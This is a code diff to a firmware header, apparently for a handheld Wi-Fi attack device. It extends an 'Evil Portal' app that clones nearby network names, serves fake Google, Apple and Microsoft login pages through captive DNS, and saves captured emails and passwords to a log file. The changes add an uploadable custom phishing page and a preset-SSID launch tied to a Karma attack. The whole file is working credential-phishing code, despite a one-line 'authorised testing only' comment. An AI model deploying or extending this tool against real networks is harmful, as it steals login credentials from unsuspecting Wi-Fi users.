@@ -2,8 +2,12 @@
 //  EvilPortalApp.h  -  Evil-twin captive portal with credential capture.
 //     Phase 1 (PICK): choose the AP name - an open "Free WiFi" or CLONE a
 //                      scanned SSID (evil twin, matched channel).
-//     Phase 2 (RUN):  SoftAP + captive DNS + fake login page (4 templates).
-//                      Captures are saved to /portal.log (survives reboot).
+//     Phase 2 (RUN):  SoftAP + captive DNS + fake login page. 4 built-in
+//                      templates, or a 5th "Custom" slot uploaded via the
+//                      Web UI (/portal_custom.html). Captures are saved to
+//                      /portal.log (survives reboot).
+//     Pass a preset SSID to the constructor to skip PICK and launch straight
+//     into RUN with that exact name - used by Karma's "launch portal" combo.
 //     Authorised testing / own networks only.
 // =============================================================================
 #pragma once
@@ -14,12 +18,23 @@
 #include <WiFi.h>
 #include <WebServer.h>
 #include <DNSServer.h>
+#include <LittleFS.h>
 
 class EvilPortalApp : public App {
 public:
-    EvilPortalApp() { title = "Evil Portal"; }
+    explicit EvilPortalApp(const char* presetSsid = nullptr) {
+        title = "Evil Portal";
+        if (presetSsid && presetSsid[0]) {
+            strncpy(_ssid, presetSsid, sizeof(_ssid) - 1);
+            _ssid[sizeof(_ssid) - 1] = 0;
+            _preset = true;
+        }
+    }
 
-    void onEnter() override { if (_mode == PICK && _n < 0) doScan(); }
+    void onEnter() override {
+        if (_preset) { _preset = false; startAp(true); return; }
+        if (_mode == PICK && _n < 0) doScan();
+    }
     void onExit()  override { stopAp(); }
 
     App* tick(Btn b) override {
@@ -70,9 +85,10 @@ public:
 
 private:
     enum Mode { PICK, RUN };
-    static constexpr int TPL_COUNT = 4;
+    static constexpr int TPL_COUNT = 5;
     static constexpr const char* TPL_NAME[TPL_COUNT] =
-        {"Generic", "Google", "Apple", "Microsoft"};
+        {"Generic", "Google", "Apple", "Microsoft", "Custom"};
+    static constexpr const char* CUSTOM_PATH = "/portal_custom.html";
 
     void drawPick() {
         char hdr[28]; snprintf(hdr, sizeof(hdr), "Portal SSID (%d)", _n < 0 ? 0 : _n);
@@ -92,11 +108,13 @@ private:
         _sel = 0; markDirty();
     }
 
-    void startAp() {
+    void startAp(bool usePreset = false) {
         uint8_t ch = 1;
-        if (_sel == 0) { strncpy(_ssid, "Free WiFi", sizeof(_ssid)); }
-        else { strncpy(_ssid, _ap[_sel-1].ssid, sizeof(_ssid)); ch = _ap[_sel-1].channel; }
-        _ssid[sizeof(_ssid)-1] = 0;
+        if (!usePreset) {
+            if (_sel == 0) { strncpy(_ssid, "Free WiFi", sizeof(_ssid)); }
+            else { strncpy(_ssid, _ap[_sel-1].ssid, sizeof(_ssid)); ch = _ap[_sel-1].channel; }
+            _ssid[sizeof(_ssid)-1] = 0;
+        }
 
         WiFi.mode(WIFI_AP);
         WiFi.softAP(_ssid, nullptr, ch, 0, 8);
@@ -114,7 +132,18 @@ private:
     }
 
     void setupRoutes() {
-        auto portal = [this]() { _http.send(200, "text/html", page()); };
+        auto portal = [this]() {
+            if (_tpl == 4) {                      // Custom: stream the uploaded file
+                File f = LittleFS.open(CUSTOM_PATH, FILE_READ);
+                if (f) { _http.streamFile(f, "text/html"); f.close(); return; }
+                _http.send(200, "text/html",
+                    "<h2>No custom portal uploaded yet</h2>"
+                    "<p>Upload an HTML file from the Web UI "
+                    "(form posting to /login with email/password fields).</p>");
+                return;
+            }
+            _http.send(200, "text/html", page());
+        };
         _http.on("/", portal);
         _http.on("/login", HTTP_POST, [this]() {
             String u = _http.arg("email"); if (!u.length()) u = _http.arg("user");
@@ -168,5 +197,6 @@ private:
     uint32_t   _captures = 0;
     uint8_t    _clients  = 0;
     bool       _showLast = false;
+    bool       _preset   = false;
     String     _last;
 };
